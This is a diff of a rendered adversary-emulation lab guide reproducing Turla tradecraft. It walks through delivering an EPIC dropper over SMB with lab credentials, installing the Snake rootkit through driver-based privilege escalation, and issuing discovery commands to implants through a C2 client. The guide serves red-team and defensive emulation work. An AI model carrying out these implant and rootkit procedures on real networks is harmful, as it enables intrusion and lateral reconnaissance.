+<li>Browser evercookie (utilized built-in <a href="https://github.com/beefproject/beef/blob/486a9bb329f46e434e40c8e8567afa2754b37517/core/main/client/session.js#L15-L16" class="outbound" target="_blank"><span>BeEF Evercookie</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> from the Browser Exploitation Framework)</li>
 <li><a href="../../../resources/setup/files/watering_hole/#fingerprinting-details-from-beef-via-evercookie-and-other-bundled-tools">Fingerprinting details</a></li>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://securelist.com/analysis/publications/65545/the-epic-turla-operation/">https://securelist.com/analysis/publications/65545/the-epic-turla-operation/</a></li>
 <li><a href="https://www.symantec.com/content/en/us/enterprise/media/security_response/whitepapers/waterbug-attack-group.pdf">https://www.symantec.com/content/en/us/enterprise/media/security_response/whitepapers/waterbug-attack-group.pdf</a></li>
@@ -336,41 +300,39 @@ update (<code v-pre>NFVersion_5e.exe</code>) bundled with EPIC (a.k.a. Tavdig/Wi
 <li><a href="https://www.welivesecurity.com/2017/06/06/turlas-watering-hole-campaign-updated-firefox-extension-abusing-instagram/">https://www.welivesecurity.com/2017/06/06/turlas-watering-hole-campaign-updated-firefox-extension-abusing-instagram/</a></li>
 <li><a href="https://github.com/samyk/evercookie">https://github.com/samyk/evercookie</a></li>
 </ul>
-<doc-anchor-target id="test-9-execute-epic">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#test-9-execute-epic">#</doc-anchor-trigger>
-        <span>Test 9: Execute EPIC</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="test-9-execute-epic">Test 9: Execute EPIC</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Test 9 emulates execution of the EPIC installer to achieve initial access and perform some discovery via the EPIC implant.</p>
 <hr>
-<doc-anchor-target id="-procedures-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-1"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your Kali C2 server</p>
 <ul>
-<li>Open a new terminal tab and name it <code v-pre>smbclient</code>. Copy the EPIC dropper executable to Windows host, Azuolas:</li>
+<li>Open a new terminal tab and name it <code translate="no" v-pre>smbclient</code>. Copy the EPIC dropper executable to Windows host, Azuolas:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-1-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.40.103/c$ -c 'put /opt/day2/turla/Resources/EPIC/SimpleDropper/SimpleDropper/bin/SimpleDropper_https.exe Users\egle\Downloads\NFVersion_5e.exe'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session as <code v-pre>Egle</code></p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session as <code translate="no" v-pre>Egle</code></p>
 <ul>
-<li><p>Open File Explorer &gt; Downloads</p>
+<li>
+<p>Open File Explorer &gt; Downloads</p>
 </li>
-<li><p>Double click on the downloaded <code v-pre>NFVersion_5e.exe</code> to run it.</p>
+<li>
+<p>Double click on the downloaded <code translate="no" v-pre>NFVersion_5e.exe</code> to run it.</p>
 </li>
-<li><p>Wait 1 minute for it to finish running.</p>
+<li>
+<p>Wait 1 minute for it to finish running.</p>
 </li>
-<li><p>Close out of all tabs and sign out of your RDP session.</p>
+<li>
+<p>Close out of all tabs and sign out of your RDP session.</p>
 </li>
-<li><p>Re-RDP to <code v-pre>Azuolas (10.100.40.103)</code> as <code v-pre>Egle</code>:</p>
+<li>
+<p>Re-RDP to <code translate="no" v-pre>Azuolas (10.100.40.103)</code> as <code translate="no" v-pre>Egle</code>:</p>
 </li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\Egle  | Producer1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -387,9 +349,13 @@ update (<code v-pre>NFVersion_5e.exe</code>) bundled with EPIC (a.k.a. Tavdig/Wi
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>Open Microsoft Edge and browse to <code v-pre>https://drebule.nk.local/owa</code>. Log in as <code v-pre>Egle</code>:</li>
+<li>Open Microsoft Edge and browse to <code translate="no" v-pre>https://drebule.nk.local/owa</code>. Log in as <code translate="no" v-pre>Egle</code>:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\Egle  | Producer1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -406,28 +372,26 @@ update (<code v-pre>NFVersion_5e.exe</code>) bundled with EPIC (a.k.a. Tavdig/Wi
 </tbody>
 </table>
 </div>
+</retype-table>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> <strong>Set a timer for 2 minutes</strong> then switch to your Kali control server terminal and
 confirm that a new implant has registered and the automated discovery output has been returned in
 the server log.</p>
 <p><strong>NOTE:</strong> The injector will wait <strong>2 minutes</strong>, before injecting EPIC&#x27;s Guard DLL into explorer.exe
 and, subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
 <ul>
-<li><p>Within the terminal window, split your terminal horizontally via right-click -&gt; split terminal. Be careful not to accidentally terminate the control server.</p>
+<li>
+<p>Within the terminal window, split your terminal horizontally via right-click -&gt; split terminal. Be careful not to accidentally terminate the control server.</p>
 </li>
-<li><p>In your lower terminal tab, task the EPIC implant with the following set of discovery commands:</p>
+<li>
+<p>In your lower terminal tab, task the EPIC implant with the following set of discovery commands:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-1-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/day2/turla/Resources/control_server
 ./evalsC2client.py --set-task 218780a0-870e-480e-b2c5dc 'exe | systeminfo &amp;&amp; net group &quot;Domain Computers&quot; /domain'</code></pre>
 </doc-codeblock></div>
 <hr>
-<doc-anchor-target id="moyai-source-code-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-1"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../resources/epic/simpledropper">EPIC Dropper</a>
 <ul>
@@ -465,12 +429,7 @@ and, subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-1"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://securelist.com/analysis/publications/65545/the-epic-turla-operation/">https://securelist.com/analysis/publications/65545/the-epic-turla-operation/</a></li>
 <li><a href="https://www.symantec.com/content/en/us/enterprise/media/security_response/whitepapers/waterbug-attack-group.pdf">https://www.symantec.com/content/en/us/enterprise/media/security_response/whitepapers/waterbug-attack-group.pdf</a></li>
@@ -481,35 +440,30 @@ and, subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
 <li><a href="https://www.welivesecurity.com/2020/03/12/tracking-turla-new-backdoor-armenian-watering-holes/">https://www.welivesecurity.com/2020/03/12/tracking-turla-new-backdoor-armenian-watering-holes/</a></li>
 <li><a href="https://www.welivesecurity.com/2017/06/06/turlas-watering-hole-campaign-updated-firefox-extension-abusing-instagram/">https://www.welivesecurity.com/2017/06/06/turlas-watering-hole-campaign-updated-firefox-extension-abusing-instagram/</a></li>
 </ul>
-<doc-anchor-target id="test-10-install-snake-on-first-target">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#test-10-install-snake-on-first-target">#</doc-anchor-trigger>
-        <span>Test 10: Install Snake on First Target</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="test-10-install-snake-on-first-target">Test 10: Install Snake on First Target</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Test 10 emulates Turla exploiting a vulnerable driver to install the Snake rootkit
-on the <code v-pre>Azuolas</code> system and then performing discovery on <code v-pre>Azuolas</code> to
+on the <code translate="no" v-pre>Azuolas</code> system and then performing discovery on <code translate="no" v-pre>Azuolas</code> to
 discover a file server and associated file server admin.</p>
 <hr>
-<doc-anchor-target id="-procedures-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-2"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
-<li><p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code v-pre>azuolas</code> as <code v-pre>egle</code>.</p>
+<li>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code translate="no" v-pre>azuolas</code> as <code translate="no" v-pre>egle</code>.</p>
 </li>
-<li><p>Open a Powershell prompt and run the following command:</p>
+<li>
+<p>Open a Powershell prompt and run the following command:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">runas /user:nk\egleadmin powershell</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>When prompted, type in the password for <code v-pre>EgleAdmin</code>:</li>
+<li>When prompted, type in the password for <code translate="no" v-pre>EgleAdmin</code>:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\EgleAdmin | Producer1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -526,28 +480,32 @@ discover a file server and associated file server admin.</p>
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>A new powershell window should pop up. Run the following command to ensure that you are running as <code v-pre>nk\EgleAdmin</code>:</li>
+<li>A new powershell window should pop up. Run the following command to ensure that you are running as <code translate="no" v-pre>nk\EgleAdmin</code>:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">whoami</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your Kali C2 server terminal window</p>
 <ul>
-<li>From your <code v-pre>smbclient</code> Kali terminal tab, transfer the Snake installer to <code v-pre>Azuolas</code>.</li>
+<li>From your <code translate="no" v-pre>smbclient</code> Kali terminal tab, transfer the Snake installer to <code translate="no" v-pre>Azuolas</code>.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.40.103/c$ -c 'put /opt/day2/turla/Resources/payloads/epic/snake.exe Users\egle\Desktop\gusbsys.exe'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code v-pre>azuolas</code> as <code v-pre>egle</code>.</p>
+<li>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code translate="no" v-pre>azuolas</code> as <code translate="no" v-pre>egle</code>.</p>
 </li>
-<li><p>Open File Explorer and browse to Desktop</p>
+<li>
+<p>Open File Explorer and browse to Desktop</p>
 </li>
-<li><p>From the <code v-pre>egle</code> (<span class="docs-emoji">&#x2757;</span> NOT <code v-pre>egleadmin</code>) powershell terminal, run the following command to execute the Snake rootkit installer with the privilege escalation option:</p>
+<li>
+<p>From the <code translate="no" v-pre>egle</code> (<span class="docs-emoji">&#x2757;</span> NOT <code translate="no" v-pre>egleadmin</code>) powershell terminal, run the following command to execute the Snake rootkit installer with the privilege escalation option:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">C:\Users\Egle\Desktop\gusbsys.exe -f</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -558,15 +516,15 @@ discover a file server and associated file server admin.</p>
 <ul>
 <li>From your lower Kali C2 terminal window, task the Snake rootkit to run the following process discovery command:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash"># Discover running processes
 cd /opt/day2/turla/Resources/control_server
 ./evalsC2client.py --set-task 534b40585d514b554844 '{&quot;type&quot;: 3, &quot;proc&quot;: &quot;tasklist.exe&quot;, &quot;args&quot;: &quot;/v&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the enumerated processes output contains a process running under <code v-pre>EgleAdmin</code></li>
+<li><span class="docs-emoji">&#x2757;</span> Verify that the enumerated processes output contains a process running under <code translate="no" v-pre>EgleAdmin</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'NK\\EgleAdmin' logs.txt -i</code></pre>
 </doc-codeblock></div>
 <blockquote>
@@ -577,28 +535,23 @@ conhost.exe                   7368 RDP-Tcp#6                  5     18,088 K Unk
 </doc-codeblock></div>
 </blockquote>
 <ul>
-<li>Wait 1 minute then execute the next discovery command to enumerate <code v-pre>EgleAdmin</code>&#x27;s groups:</li>
+<li>Wait 1 minute then execute the next discovery command to enumerate <code translate="no" v-pre>EgleAdmin</code>&#x27;s groups:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-7" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash"># Enumerate details on EgleAdmin to find group membership
 ./evalsC2client.py --set-task 534b40585d514b554844 '{&quot;type&quot;: 3, &quot;proc&quot;: &quot;net.exe&quot;, &quot;args&quot;: &quot;user /domain EgleAdmin&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that <code v-pre>File Server Admins</code> is listed as one of the groups that <code v-pre>EgleAdmin</code> is a member of.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that <code translate="no" v-pre>File Server Admins</code> is listed as one of the groups that <code translate="no" v-pre>EgleAdmin</code> is a member of.</p>
 <ul>
 <li>Wait 1 minute then execute the next discovery command to the drive mapped to the file server:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-8" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash"># Discover that the local machine has a drive mapped to the file server
 ./evalsC2client.py --set-task 534b40585d514b554844 '{&quot;type&quot;: 3, &quot;proc&quot;: &quot;net.exe&quot;, &quot;args&quot;: &quot;use&quot;, &quot;runas&quot;: &quot;nk\\Egle&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that the home drive is mapped to the file server host <code v-pre>berzas (10.100.30.204)</code>.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that the home drive is mapped to the file server host <code translate="no" v-pre>berzas (10.100.30.204)</code>.</p>
 <hr>
-<doc-anchor-target id="moyai-source-code-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-2"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li>EPIC
 <ul>
@@ -635,45 +588,33 @@ conhost.exe                   7368 RDP-Tcp#6                  5     18,088 K Unk
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-2"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
-<li><a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2014/08/20082358/uroburos.pdf" class="outbound" target="_blank"><span>Report 9: Securelist/Artemon- Uroburos</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://artemonsecurity.com/snake_whitepaper.pdf" class="outbound" target="_blank"><span>Report 10: BAE/Artemon- Snake</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://public.gdatasoftware.com/Web/Content/INT/Blog/2014/02_2014/documents/GData_Uroburos_RedPaper_EN_v1.pdf" class="outbound" target="_blank"><span>Report 11: GData- Uroburos</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.circl.lu/pub/tr-25/" class="outbound" target="_blank"><span>Report 12: CIRCL- TR-25</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.gdatasoftware.com/blog/2014/03/23966-uroburos-deeper-travel-into-kernel-protection-mitigation" class="outbound" target="_blank"><span>Report 13: GData- Kernel Protection Mitigation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.gdatasoftware.com/blog/2014/06/23953-analysis-of-uroburos-using-windbg" class="outbound" target="_blank"><span>Report 14: GData- using WinDbg</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.gdatasoftware.com/blog/2015/01/23926-analysis-of-project-cobra" class="outbound" target="_blank"><span>Report 16: GData- Project Cobra</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://blog.tetrane.com/2019/Analysis-Uroburos-Malware-REVEN.html" class="outbound" target="_blank"><span>Report 17: Tetrane- Uroburos with REVEN</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://blog.talosintelligence.com/2014/04/snake-campaign-few-words-about-uroburos.html" class="outbound" target="_blank"><span>Report 18: Talos- Snake Campaign</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.lastline.com/labsblog/dissecting-turla-rootkit-malware-using-dynamic-analysis/" class="outbound" target="_blank"><span>Report 19: Lastline- Dissecting Turla Rootkit</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.lastline.com/labsblog/turla-apt-group-gives-their-kernel-exploit-a-makeover/" class="outbound" target="_blank"><span>Report 20: Lastline- Kernel Exploit Makeover</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
